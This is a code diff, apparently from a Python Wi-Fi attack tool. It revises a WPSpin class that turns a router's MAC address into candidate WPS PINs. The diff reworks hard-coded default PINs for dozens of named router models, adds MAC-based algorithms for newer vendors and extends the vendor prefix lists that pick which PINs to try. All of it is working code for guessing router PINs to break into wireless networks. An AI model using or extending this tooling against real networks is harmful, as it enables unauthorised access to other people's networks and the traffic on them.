-            'pinTDW8961ND_B0487AF0B108': {'name': 'TP-Link TD-W8961ND', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 57739601},
-            'pinTDW8961ND_B0487AD5E7A6': {'name': 'TP-Link TD-W8961ND', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 40184708},
-            'pinTDW8961ND_B0487AD5E066': {'name': 'TP-Link TD-W8961ND', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 40166148},
-            'pinTDW8961ND_F8D118F2DFA': {'name': 'TP-Link TD-W8961ND', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 93834186},
-            'pinTDW8961ND_F8D118F21A3': {'name': 'TP-Link TD-W8961ND', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 93802598},
-            'pinTDW8961ND_B0487AD1D0EB': {'name': 'TP-Link TD-W8961ND', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 37505073},
-            'pinTDW8961ND_B0487AF5D82B': {'name': 'TP-Link TD-W8961ND', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 61116597},
-            'pinTDW8961ND_B0487AD1CCCA': {'name': 'TP-Link TD-W8961ND', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 37494506},
-            'pinTDW8961ND_B0487AD1CC9E': {'name': 'TP-Link TD-W8961ND', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 37494063},
-            'pinTDW8961ND_B0487AD1CAA5': {'name': 'TP-Link TD-W8961ND', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 37489014},
-            'pinTDW8961ND_B0487AD1CD68': {'name': 'TP-Link TD-W8961ND', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 37496081},
-            'pinTDW8961ND_B0487AD1CCDC9': {'name': 'TP-Link TD-W8961ND', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 37494650},
-            # Netgear devices
-            'pinNetgearDGN1000': {'name': 'Netgear DGN1000', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 19004938},
-            'pinNetgearDGN1000_2': {'name': 'Netgear DGN1000', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 82234577},
-            'pinNetgearDGN1000_3': {'name': 'Netgear DGN1000', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 30022645},
-            'pinNetgearDGN1000_4': {'name': 'Netgear DGN1000', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 32312966},
-            'pinNetgearDGN1000_5': {'name': 'Netgear DGN1000', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 27334959},
-            'pinNetgearWNR2000': {'name': 'Netgear WNR2000', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 50292127},
-            'pinNetgearDGN2000': {'name': 'Netgear DGN2000', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 38686191},
-            'pinNetgearDG834GU': {'name': 'Netgear DG834GU', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 64426679},
-            # Belkin devices
-            'pinBelkinF9J1102': {'name': 'Belkin F9J1102 v1', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 19366838},
-            'pinBelkinF9J1102_2': {'name': 'Belkin F9J1102 v1', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 87279320},
-            'pinBelkinF9J1102_3': {'name': 'Belkin F9J1102 v1', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 83469909},
-            'pinBelkinF7D4401': {'name': 'Belkin F7D4401 v1', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 15310828},
-            'pinBelkinF7D4401_2': {'name': 'Belkin F7D4401 v1', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 36323364},
-            'pinBelkinF7D4401_3': {'name': 'Belkin F7D4401 v1', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 17579957},
-            'pinBelkinF5D8635': {'name': 'Belkin F5D8635-4v1', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 12885381},
-            'pinBelkinF5D8635_2': {'name': 'Belkin F5D8635-4v1', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 29874590},
-            # Netcomm devices
-            'pinNetcommNB6Plus4W': {'name': 'Netcomm NB6Plus4W', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 13948696},
-            'pinNetcommNB6Plus4W_2': {'name': 'Netcomm NB6Plus4W', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 17002318},
-            'pinNetcommNB304N': {'name': 'Netcomm NB304N', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 71876160},
-
-            # D-Link devices
-            'pinDLinkDIR655': {'name': 'D-Link DIR-655', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 95061771},
-            'pinDLinkDSL2740B_F1': {'name': 'D-Link DSL-2740B-F1', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 44686871},
-            'pinDLinkDSL2740B': {'name': 'D-Link DSL-2740B', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 59185239},
-
-            # Talk Talk Devices
-            'pinTalkTalk4E26D4': {'name': 'TalkTalk', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 51217563},
-
-            # Billion devices
-            'pinBillion7800NL': {'name': 'Billion BiPac 7800NL', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 19951683},
-
-            # MediaPack devices
-            'pinMediaPack252MP252BW': {'name': 'MediaPack 252 MP-252BW', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 38384127},
-            'pinMediaPack252MP252BW2': {'name': 'MediaPack 252 MP-252BW', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 38322921},
-            'pinMediaPack252MP252BW3': {'name': 'MediaPack 252 MP-252BW', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 42390480},
-
-            # Asus devices
-            'pinAsusDSLN10': {'name': 'ASUS DSL-N10', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 77898951},
-
-            # Edimax devices (extended static)
-            'pinEdimax2': {'name': 'Edimax v2', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 26713366},
-
-            # Sapido devices
-            'pinSapidoRB1602': {'name': 'Sapido RB-1602', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 79679190},
+            'pin24':     {'name': '24-bit PIN',      'mode': self.ALGO_MAC, 'gen': self.pin24},
+            'pin28':     {'name': '28-bit PIN',      'mode': self.ALGO_MAC, 'gen': self.pin28},
+            'pin32':     {'name': '32-bit PIN',      'mode': self.ALGO_MAC, 'gen': self.pin32},
+            'pinDLink':  {'name': 'D-Link PIN',      'mode': self.ALGO_MAC, 'gen': self.pinDLink},
+            'pinDLink1': {'name': 'D-Link PIN +1',   'mode': self.ALGO_MAC, 'gen': self.pinDLink1},
+            'pinASUS':   {'name': 'ASUS PIN',        'mode': self.ALGO_MAC, 'gen': self.pinASUS},
+            'pinAirocon':{'name': 'Airocon Realtek', 'mode': self.ALGO_MAC, 'gen': self.pinAirocon},
+            'pinEmpty':  {'name': 'Empty PIN',       'mode': self.ALGO_EMPTY, 'gen': lambda mac: ''},
+            'pinCisco':      {'name': 'Cisco',           'mode': self.ALGO_STATIC, 'gen': lambda mac: 1234567},
+            'pinBrcm1':      {'name': 'Broadcom 1',      'mode': self.ALGO_STATIC, 'gen': lambda mac: 2017252},
+            'pinBrcm2':      {'name': 'Broadcom 2',      'mode': self.ALGO_STATIC, 'gen': lambda mac: 4626484},
+            'pinBrcm3':      {'name': 'Broadcom 3',      'mode': self.ALGO_STATIC, 'gen': lambda mac: 7622990},
+            'pinBrcm4':      {'name': 'Broadcom 4',      'mode': self.ALGO_STATIC, 'gen': lambda mac: 6232714},
+            'pinBrcm5':      {'name': 'Broadcom 5',      'mode': self.ALGO_STATIC, 'gen': lambda mac: 1086411},
+            'pinBrcm6':      {'name': 'Broadcom 6',      'mode': self.ALGO_STATIC, 'gen': lambda mac: 3195719},
+            'pinAirc1':      {'name': 'Airocon 1',       'mode': self.ALGO_STATIC, 'gen': lambda mac: 3043203},
+            'pinAirc2':      {'name': 'Airocon 2',       'mode': self.ALGO_STATIC, 'gen': lambda mac: 7141225},
+            'pinDSL2740R':   {'name': 'DSL-2740R',       'mode': self.ALGO_STATIC, 'gen': lambda mac: 6817554},
+            'pinRealtek1':   {'name': 'Realtek 1',       'mode': self.ALGO_STATIC, 'gen': lambda mac: 9566146},
+            'pinRealtek2':   {'name': 'Realtek 2',       'mode': self.ALGO_STATIC, 'gen': lambda mac: 9571911},
+            'pinRealtek3':   {'name': 'Realtek 3',       'mode': self.ALGO_STATIC, 'gen': lambda mac: 4856371},
+            'pinUpvel':      {'name': 'Upvel',            'mode': self.ALGO_STATIC, 'gen': lambda mac: 2085483},
+            'pinUR814AC':    {'name': 'UR-814AC',         'mode': self.ALGO_STATIC, 'gen': lambda mac: 4397768},
+            'pinUR825AC':    {'name': 'UR-825AC',         'mode': self.ALGO_STATIC, 'gen': lambda mac: 529417},
+            'pinOnlime':     {'name': 'Onlime',           'mode': self.ALGO_STATIC, 'gen': lambda mac: 9995604},
+            'pinEdimax':     {'name': 'Edimax',           'mode': self.ALGO_STATIC, 'gen': lambda mac: 3561153},
+            'pinEdimax2':    {'name': 'Edimax v2',        'mode': self.ALGO_STATIC, 'gen': lambda mac: 26713366},
+            'pinThomson':    {'name': 'Thomson',          'mode': self.ALGO_STATIC, 'gen': lambda mac: 6795814},
+            'pinHG532x':     {'name': 'HG532x',           'mode': self.ALGO_STATIC, 'gen': lambda mac: 3425928},
+            'pinH108L':      {'name': 'H108L',            'mode': self.ALGO_STATIC, 'gen': lambda mac: 9422988},
+            'pinONO':        {'name': 'CBN ONO',          'mode': self.ALGO_STATIC, 'gen': lambda mac: 9575521},
+            # TP-Link static PINs
+            'pinTLWR741N':           {'name': 'TP-Link WR741N',        'mode': self.ALGO_STATIC, 'gen': lambda mac: 66870913},
+            'pinTLWR841N':           {'name': 'TP-Link WR841N',        'mode': self.ALGO_STATIC, 'gen': lambda mac: 85075542},
+            'pinTLWR842ND':          {'name': 'TP-Link WR842ND',       'mode': self.ALGO_STATIC, 'gen': lambda mac: 55117319},
+            'pinTDW8960N':           {'name': 'TP-Link TD-W8960N',     'mode': self.ALGO_STATIC, 'gen': lambda mac: 37211202},
+            'pinTDW8961ND':          {'name': 'TP-Link TD-W8961ND',    'mode': self.ALGO_STATIC, 'gen': lambda mac: 56738209},
+            # Netgear static PINs
+            'pinNetgearDGN1000':     {'name': 'Netgear DGN1000',       'mode': self.ALGO_STATIC, 'gen': lambda mac: 19004938},
+            'pinNetgearDGN1000_2':   {'name': 'Netgear DGN1000 v2',    'mode': self.ALGO_STATIC, 'gen': lambda mac: 82234577},
+            'pinNetgearDGN1000_3':   {'name': 'Netgear DGN1000 v3',    'mode': self.ALGO_STATIC, 'gen': lambda mac: 30022645},
+            'pinNetgearWNR2000':     {'name': 'Netgear WNR2000',       'mode': self.ALGO_STATIC, 'gen': lambda mac: 50292127},
+            'pinNetgearDGN2000':     {'name': 'Netgear DGN2000',       'mode': self.ALGO_STATIC, 'gen': lambda mac: 38686191},
+            # Belkin static PINs
+            'pinBelkinF9J1102':      {'name': 'Belkin F9J1102',        'mode': self.ALGO_STATIC, 'gen': lambda mac: 19366838},
+            'pinBelkinF7D4401':      {'name': 'Belkin F7D4401',        'mode': self.ALGO_STATIC, 'gen': lambda mac: 15310828},
+            'pinBelkinF5D8635':      {'name': 'Belkin F5D8635',        'mode': self.ALGO_STATIC, 'gen': lambda mac: 12885381},
+            # Netcomm static PINs
+            'pinNetcommNB6Plus4W':   {'name': 'Netcomm NB6Plus4W',     'mode': self.ALGO_STATIC, 'gen': lambda mac: 13948696},
+            'pinNetcommNB304N':      {'name': 'Netcomm NB304N',        'mode': self.ALGO_STATIC, 'gen': lambda mac: 71876160},
+            # D-Link static PINs
+            'pinDLinkDIR655':        {'name': 'D-Link DIR-655',        'mode': self.ALGO_STATIC, 'gen': lambda mac: 95061771},
+            'pinDLinkDSL2740B':      {'name': 'D-Link DSL-2740B',      'mode': self.ALGO_STATIC, 'gen': lambda mac: 59185239},
+            # Misc static PINs
+            'pinTalkTalk':           {'name': 'TalkTalk',              'mode': self.ALGO_STATIC, 'gen': lambda mac: 51217563},
+            'pinBillion7800NL':      {'name': 'Billion BiPac 7800NL',  'mode': self.ALGO_STATIC, 'gen': lambda mac: 19951683},
+            'pinSapidoRB1602':       {'name': 'Sapido RB-1602',        'mode': self.ALGO_STATIC, 'gen': lambda mac: 79679190},
+            'pinAsusDSLN10':         {'name': 'ASUS DSL-N10',          'mode': self.ALGO_STATIC, 'gen': lambda mac: 77898951},
+            'pinMediaPack252BW':     {'name': 'MediaPack 252 MP-252BW','mode': self.ALGO_STATIC, 'gen': lambda mac: 38384127},
+            # Comtrend ISP routers
+            'pinComtrend_AR5381u':   {'name': 'Comtrend AR-5381u',     'mode': self.ALGO_STATIC, 'gen': lambda mac: 44490739},
+            'pinComtrend_VR3026e':   {'name': 'Comtrend VR-3026e',     'mode': self.ALGO_STATIC, 'gen': lambda mac: 20854836},
+            'pinComtrend_CT5365':    {'name': 'Comtrend CT-5365',      'mode': self.ALGO_STATIC, 'gen': lambda mac: 65843186},
+            # MikroTik
+            'pinMikrotikHAP':        {'name': 'MikroTik hAP',         'mode': self.ALGO_STATIC, 'gen': lambda mac: 12345670},
             # New MAC-based algorithms
-            'pinEasybox': {'name': 'EasyBox', 'mode': self.ALGO_MAC, 'gen': self.pinEasybox},
-            'pinArris': {'name': 'Arris', 'mode': self.ALGO_MAC, 'gen': self.pinArris},
-            'pinTrendNet': {'name': 'TrendNet',              'mode': self.ALGO_MAC, 'gen': self.pinTrendNet},
-            # Vendor-specific modern algorithms
-            'pinZyxel':      {'name': 'Zyxel',               'mode': self.ALGO_MAC, 'gen': self.pinZyxel},
-            'pinBSS':        {'name': 'BSS/MediaLink',        'mode': self.ALGO_MAC, 'gen': self.pinBSS},
-            'pinAVMFritz':   {'name': 'AVM FRITZ!Box',        'mode': self.ALGO_MAC, 'gen': self.pinAVMFritz},
-            'pinBuffalo':    {'name': 'Buffalo WHR/LS',        'mode': self.ALGO_MAC, 'gen': self.pinBuffalo},
-            'pinAlcatel':    {'name': 'Alcatel/Nokia ONT',     'mode': self.ALGO_MAC, 'gen': self.pinAlcatel},
-            'pinTechnicolor':{'name': 'Technicolor/Thomson',   'mode': self.ALGO_MAC, 'gen': self.pinTechnicolor},
-            # CSV database-backed static PINs (loaded per-MAC at runtime)
+            'pinEasybox':    {'name': 'EasyBox',           'mode': self.ALGO_MAC, 'gen': self.pinEasybox},
+            'pinArris':      {'name': 'Arris',             'mode': self.ALGO_MAC, 'gen': self.pinArris},
+            'pinTrendNet':   {'name': 'TrendNet',          'mode': self.ALGO_MAC, 'gen': self.pinTrendNet},
+            'pinZyxel':      {'name': 'Zyxel',             'mode': self.ALGO_MAC, 'gen': self.pinZyxel},
+            'pinBSS':        {'name': 'BSS/MediaLink',     'mode': self.ALGO_MAC, 'gen': self.pinBSS},
+            'pinAVMFritz':   {'name': 'AVM FRITZ!Box',     'mode': self.ALGO_MAC, 'gen': self.pinAVMFritz},
+            'pinBuffalo':    {'name': 'Buffalo WHR/LS',    'mode': self.ALGO_MAC, 'gen': self.pinBuffalo},
+            'pinAlcatel':    {'name': 'Alcatel/Nokia ONT', 'mode': self.ALGO_MAC, 'gen': self.pinAlcatel},
+            'pinTechnicolor':{'name': 'Technicolor/Thomson','mode': self.ALGO_MAC,'gen': self.pinTechnicolor},
+            # CSV database-backed static PINs
             'pinGeneric': {'name': 'Static (DB)', 'mode': self.ALGO_STATIC_DB, 'gen': lambda mac: '', 'static': []},
-
-            # ── 3WiFi extended algorithms (ported from 3wifi-wpspin) ─────────────
-
-            # Extended bit-range variants (whole MAC integer truncated)
-            'pin36':  {'name': '36-bit PIN',          'mode': self.ALGO_MAC, 'gen': self.pin36},
-            'pin40':  {'name': '40-bit PIN',          'mode': self.ALGO_MAC, 'gen': self.pin40},
-            'pin44':  {'name': '44-bit PIN',          'mode': self.ALGO_MAC, 'gen': self.pin44},
-            'pin48':  {'name': '48-bit PIN',          'mode': self.ALGO_MAC, 'gen': self.pin48},
-
+            # 3WiFi extended bit-range variants
+            'pin36':  {'name': '36-bit PIN',           'mode': self.ALGO_MAC, 'gen': self.pin36},
+            'pin40':  {'name': '40-bit PIN',           'mode': self.ALGO_MAC, 'gen': self.pin40},
+            'pin44':  {'name': '44-bit PIN',           'mode': self.ALGO_MAC, 'gen': self.pin44},
+            'pin48':  {'name': '48-bit PIN',           'mode': self.ALGO_MAC, 'gen': self.pin48},
             # Byte-reversal variants
             'pin24rh': {'name': 'Reverse-byte 24-bit', 'mode': self.ALGO_MAC, 'gen': self.pin24rh},
             'pin32rh': {'name': 'Reverse-byte 32-bit', 'mode': self.ALGO_MAC, 'gen': self.pin32rh},
             'pin48rh': {'name': 'Reverse-byte 48-bit', 'mode': self.ALGO_MAC, 'gen': self.pin48rh},
-
             # Nibble-reversal variants
-            'pin24rn': {'name': 'Reverse-nibble 24-bit', 'mode': self.ALGO_MAC, 'gen': self.pin24rn},
-            'pin32rn': {'name': 'Reverse-nibble 32-bit', 'mode': self.ALGO_MAC, 'gen': self.pin32rn},
-            'pin48rn': {'name': 'Reverse-nibble 48-bit', 'mode': self.ALGO_MAC, 'gen': self.pin48rn},
-
+            'pin24rn': {'name': 'Reverse-nibble 24-bit','mode': self.ALGO_MAC, 'gen': self.pin24rn},
+            'pin32rn': {'name': 'Reverse-nibble 32-bit','mode': self.ALGO_MAC, 'gen': self.pin32rn},
+            'pin48rn': {'name': 'Reverse-nibble 48-bit','mode': self.ALGO_MAC, 'gen': self.pin48rn},
             # Bit-reversal variants
             'pin24rb': {'name': 'Reverse-bits 24-bit', 'mode': self.ALGO_MAC, 'gen': self.pin24rb},
             'pin32rb': {'name': 'Reverse-bits 32-bit', 'mode': self.ALGO_MAC, 'gen': self.pin32rb},
             'pin48rb': {'name': 'Reverse-bits 48-bit', 'mode': self.ALGO_MAC, 'gen': self.pin48rb},
-
             # NIC arithmetic
-            'pinInvNIC':    {'name': 'Inv NIC to PIN', 'mode': self.ALGO_MAC, 'gen': self.pinInvNIC},
-            'pinNIC2':      {'name': 'NIC * 2',        'mode': self.ALGO_MAC, 'gen': self.pinNIC2},
-            'pinNIC3':      {'name': 'NIC * 3',        'mode': self.ALGO_MAC, 'gen': self.pinNIC3},
-
+            'pinInvNIC':    {'name': 'Inv NIC',         'mode': self.ALGO_MAC, 'gen': self.pinInvNIC},
+            'pinNIC2':      {'name': 'NIC × 2',         'mode': self.ALGO_MAC, 'gen': self.pinNIC2},
+            'pinNIC3':      {'name': 'NIC × 3',         'mode': self.ALGO_MAC, 'gen': self.pinNIC3},
             # OUI ↔ NIC arithmetic
-            'pinOUIaddNIC': {'name': 'OUI + NIC',      'mode': self.ALGO_MAC, 'gen': self.pinOUIaddNIC},
-            'pinOUIsubNIC': {'name': 'OUI - NIC',      'mode': self.ALGO_MAC, 'gen': self.pinOUIsubNIC},
-            'pinOUIxorNIC': {'name': 'OUI ^ NIC',      'mode': self.ALGO_MAC, 'gen': self.pinOUIxorNIC},
-
-            # MAC+SN algorithms (Arcadyan/Vodafone DSL engine — SN='' uses MAC-derived fallback)
-            'pinBelkin':     {'name': 'Belkin',            'mode': self.ALGO_MACSN, 'gen': self.pinBelkin},
-            'pinEasyBoxDSL': {'name': 'EasyBox DSL',       'mode': self.ALGO_MACSN, 'gen': self.pinEasyBoxDSL},
-            'pinLivebox':    {'name': 'Livebox Arcadyan',  'mode': self.ALGO_MACSN, 'gen': self.pinLivebox},
-
-            # ── Newer-model algorithms (added 2024) ──────────────────────────
-            'pinZTE':      {'name': 'ZTE ZXHN',         'mode': self.ALGO_MAC, 'gen': self.pinZTE},
-            'pinXiaomi':   {'name': 'Xiaomi/Redmi',     'mode': self.ALGO_MAC, 'gen': self.pinXiaomi},
-            'pinNetgear':  {'name': 'Netgear',          'mode': self.ALGO_MAC, 'gen': self.pinNetgear},
-            'pinSagemcom': {'name': 'Sagemcom',         'mode': self.ALGO_MAC, 'gen': self.pinSagemcom},
-
-            # Static PINs for Comtrend ISP routers (common in Asia/Europe)
-            'pinComtrend_AR5381u': {'name': 'Comtrend AR-5381u', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 44490739},
-            'pinComtrend_VR3026e': {'name': 'Comtrend VR-3026e', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 20854836},
-            'pinComtrend_CT5365':  {'name': 'Comtrend CT-5365',  'mode': self.ALGO_STATIC, 'gen': lambda mac: 65843186},
-
-            # Static PINs for Mikrotik hAP series
-            'pinMikrotikHAP': {'name': 'MikroTik hAP',  'mode': self.ALGO_STATIC, 'gen': lambda mac: 12345670},
+            'pinOUIaddNIC': {'name': 'OUI + NIC',       'mode': self.ALGO_MAC, 'gen': self.pinOUIaddNIC},
+            'pinOUIsubNIC': {'name': 'OUI − NIC',       'mode': self.ALGO_MAC, 'gen': self.pinOUIsubNIC},
+            'pinOUIxorNIC': {'name': 'OUI ^ NIC',       'mode': self.ALGO_MAC, 'gen': self.pinOUIxorNIC},
+            # MAC+SN DSL engine
+            'pinBelkin':     {'name': 'Belkin DSL',         'mode': self.ALGO_MACSN, 'gen': self.pinBelkin},
+            'pinEasyBoxDSL': {'name': 'EasyBox DSL',        'mode': self.ALGO_MACSN, 'gen': self.pinEasyBoxDSL},
+            'pinLivebox':    {'name': 'Livebox Arcadyan',   'mode': self.ALGO_MACSN, 'gen': self.pinLivebox},
+            # 2024+ vendor-specific
+            'pinZTE':        {'name': 'ZTE ZXHN',           'mode': self.ALGO_MAC, 'gen': self.pinZTE},
+            'pinXiaomi':     {'name': 'Xiaomi/Redmi',       'mode': self.ALGO_MAC, 'gen': self.pinXiaomi},
+            'pinNetgear':    {'name': 'Netgear',            'mode': self.ALGO_MAC, 'gen': self.pinNetgear},
+            'pinSagemcom':   {'name': 'Sagemcom',           'mode': self.ALGO_MAC, 'gen': self.pinSagemcom},
+            # Mercusys (TP-Link sub-brand, popular in Asia 2022-2025)
+            'pinMercusys':   {'name': 'Mercusys',           'mode': self.ALGO_MAC, 'gen': self.pinMercusys},
+            # Ruijie / Reyee (Chinese ISP, common in SE Asia)
+            'pinRuijie':     {'name': 'Ruijie/Reyee',       'mode': self.ALGO_MAC, 'gen': self.pinRuijie},
+            # GL.iNet travel routers
+            'pinGLiNet':     {'name': 'GL.iNet',            'mode': self.ALGO_MAC, 'gen': self.pinGLiNet},
         }
-
 
     @staticmethod
     def checksum(pin):
-        """
-        Standard WPS checksum algorithm.
-        @pin — A 7 digit pin to calculate the checksum for.
-        Returns the checksum value.
-        """
+        """Standard WPS 8-digit PIN checksum (last digit)."""
         accum = 0
         while pin:
             accum += (3 * (pin % 10))
@@ -700,23 +685,15 @@ class WPSpin:
         return (10 - accum % 10) % 10
 
     def generate(self, algo, mac):
-        """
-        WPS pin generator
-        @algo — the WPS pin algorithm ID
-        Returns the WPS pin string value
-        """
         mac = NetworkAddress(mac)
         if algo not in self.algos:
-            raise ValueError(f'{err} Invalid WPS pin algorithm')
+            raise ValueError(f'{err} Invalid WPS pin algorithm: {algo}')
         algo_entry = self.algos[algo]
-        # ALGO_MACSN: pass mac integer + empty serial number (no SN from WPS scan)
         if algo_entry['mode'] == self.ALGO_MACSN:
             pin = algo_entry['gen'](mac, '')
         else:
             pin = algo_entry['gen'](mac)
-        # If the generator already returned a string (pre-formatted with checksum
-        # or an empty placeholder), return it directly — do NOT run the integer
-        # checksum pipeline on it, which would raise a TypeError.
+        # Pre-formatted strings (already include checksum digit) — return as-is
         if isinstance(pin, str):
             return pin
         pin = pin % 10000000
@@ -724,97 +701,93 @@ class WPSpin:
         return pin.zfill(8)
 
     def getAll(self, mac, get_static=True):
-        """
-        Get all WPS pin's for single MAC
-        """
         res = []
+        seen_pins = set()
         for ID, algo in self.algos.items():
             if algo['mode'] == self.ALGO_STATIC_DB:
                 continue
             if algo['mode'] == self.ALGO_STATIC and not get_static:
                 continue
-            item = {}
-            item['id'] = ID
+            item = {'id': ID}
             if algo['mode'] == self.ALGO_STATIC:
                 item['name'] = 'Static PIN — ' + algo['name']
             else:
                 item['name'] = algo['name']
             item['pin'] = self.generate(ID, mac)
-            res.append(item)
+            if item['pin'] and item['pin'] not in seen_pins:
+                seen_pins.add(item['pin'])
+                res.append(item)
         return res
 
     def getList(self, mac, get_static=True):
-        """
-        Get all WPS pin's for single MAC as list
-        """
         res = []
+        seen = set()
         for ID, algo in self.algos.items():
             if algo['mode'] == self.ALGO_STATIC_DB:
                 continue
             if algo['mode'] == self.ALGO_STATIC and not get_static:
                 continue
-            res.append(self.generate(ID, mac))
+            p = self.generate(ID, mac)
+            if p and p not in seen:
+                seen.add(p)
+                res.append(p)
         return res
 
     def getSuggested(self, mac):
-        """
-        Get all suggested WPS pin's for single MAC
-        """
         algos = self._suggest(mac)
         res = []
+        seen_pins = set()
         for ID in algos:
             algo = self.algos[ID]
-            item = {}
-            item['id'] = ID
+            item = {'id': ID}
             if algo['mode'] == self.ALGO_STATIC_DB:
-                # Expand CSV-backed static PINs into individual entries
                 for static_pin in self.algos['pinGeneric']['static']:
-                    if static_pin:
+                    if static_pin and static_pin not in seen_pins:
+                        seen_pins.add(static_pin)
                         res.append({'id': 'pinGeneric', 'name': 'Static PIN (DB)', 'pin': static_pin})
             elif algo['mode'] == self.ALGO_STATIC:
                 item['name'] = 'Static PIN — ' + algo['name']
                 item['pin'] = self.generate(ID, mac)
-                res.append(item)
+                if item['pin'] and item['pin'] not in seen_pins:
+                    seen_pins.add(item['pin'])
+                    res.append(item)
             else:
                 item['name'] = algo['name']
                 item['pin'] = self.generate(ID, mac)
-                res.append(item)
+                if item['pin'] and item['pin'] not in seen_pins:
+                    seen_pins.add(item['pin'])
+                    res.append(item)
         self.algos['pinGeneric']['static'].clear()
         return res
 
     def getSuggestedList(self, mac):
-        """
-        Get all suggested WPS pin's for single MAC as list.
-        CSV-backed (ALGO_STATIC_DB) entries are expanded directly;
-        computed algos are generated normally; empty results are skipped.
-        """
         algos = self._suggest(mac)
         res = []
+        seen = set()
         for algo_id in algos:
             algo = self.algos[algo_id]
             if algo['mode'] == self.ALGO_STATIC_DB:
-                # Expand static CSV pins directly — do NOT call generate()
-                res.extend(p for p in self.algos['pinGeneric']['static'] if p)
+                for p in self.algos['pinGeneric']['static']:
+                    if p and p not in seen:
+                        seen.add(p)
+                        res.append(p)
             else:
                 pin = self.generate(algo_id, mac)
-                if pin:  # skip empty placeholders (e.g. pinEmpty on miss)
+                if pin and pin not in seen:
+                    seen.add(pin)
                     res.append(pin)
-        # Clear CSV cache so it is fresh for the next MAC lookup
         self.algos['pinGeneric']['static'].clear()
         return res
 
     def getLikely(self, mac):
         res = self.getSuggestedList(mac)
-        if res:
-            return res[0]
-        else:
-            return None
+        return res[0] if res else None
 
     def append_from_pin_csv(self, pin_file_path, mac):
         """Load static PINs from pins.csv for the given MAC prefix."""
         try:
             mac_clean = mac.replace(':', '').upper()
-            with open(pin_file_path, newline='') as csvfile:
+            with open(pin_file_path, newline='', encoding='utf-8', errors='replace') as csvfile:
                 reader = csv.reader(csvfile)
                 for row in reader:
                     if len(row) >= 2:
@@ -823,19 +796,16 @@ class WPSpin:
                             self.algos['pinGeneric']['static'].append(row[0])
         except FileNotFoundError:
             pass
+        except Exception:
+            pass
 
     def _suggest(self, mac):
-        """
-        Get algos suggestions for single MAC
-        Returns the algo ID
-        """
-        # Load CSV-backed static PINs before stripping MAC colons
+        """Get suggested algorithm IDs for a given MAC address."""
         pins_csv = os.path.join(os.path.dirname(os.path.realpath(__file__)), 'pins.csv')
         self.append_from_pin_csv(pins_csv, mac)
 
         mac = mac.replace(':', '').upper()
         algorithms = {
-            # ── Commonly matched 24-bit MAC PIN ──────────────────────────────
             'pin24': (
                 '04BF6D', '0E5D4E', '107BEF', '14A9E3', '28285D', '2A285D',
                 '32B2DC', '381766', '404A03', '4E5D4E', '5067F0', '5CF4AB',
@@ -861,37 +831,39 @@ class WPSpin:
                 'D86CE9', 'DC7144', '801F02', 'E47CF9', '000CF6', '00A026',
                 'A0F3C1', '647002', 'B0487A', 'F81A67', 'F8D111', '34BA9A',
                 'B4944E',
-                # ── TP-Link (modern) ─────────────────────────────────────────
+                # TP-Link modern
                 '1C61B4', '50BD5F', 'B0BE76', 'A44EE7', '50C7BF', '9C53CD',
                 'C025A2', '1C3BF3', '3C7A8A', '54C80F', '98DAC4', 'A42BB0',
                 'C4E984', '00904C', '7092F1', 'D46E5C', 'F4F26D', '84EB18',
                 'B8D50B', '04D4C4', '5488B6', 'C006C3', 'D46AA8', 'EC086B',
                 '78328A', 'C89346', '40A5EF', '8C59C3', '30B49E', '200BC7',
                 '4C9EFF', 'A0F3C1', '00904C', 'F4F26D', '80EA96',
-                # ── ZTE ──────────────────────────────────────────────────────
+                # TP-Link AX/WiFi6 2022-2025
+                '1C3B03', '3C84C4', '48A2E6', '6C5AB0', '8C8D28', 'B066D9',
+                'DC2B2A', 'E84DD0', '040BDD', '14EBE4', '2C3B82', '603168',
+                '78110D', 'AC84C6', 'D8C8E9', 'F8470F',
+                # ZTE
                 '28D18F', '0015EB', '4C54B9', '9C4B5F', '7C4F1E', '00E0FC',
                 'BC3F8F', '48A4D2', 'B4B362', '702E22', '74B57E', 'C8D15E',
                 'E09088', '4C09D4', '88B111', '04E035', '20F3A3', '54B827',
                 'B4B362', '483CE3', '64136C', '74A78E',
-                # ── Tenda ────────────────────────────────────────────────────
+                # Tenda
                 'C83A35', '4CCBB5', '00E04C', '7CA23E', '18D61F', 'BC5141',
                 'E8B4C8', '1040F3', '2C4D54', 'D0C7C0', 'CC7DED', 'C8D15E',
-                # ── Mercusys / newer TP-Link sub-brand ───────────────────────
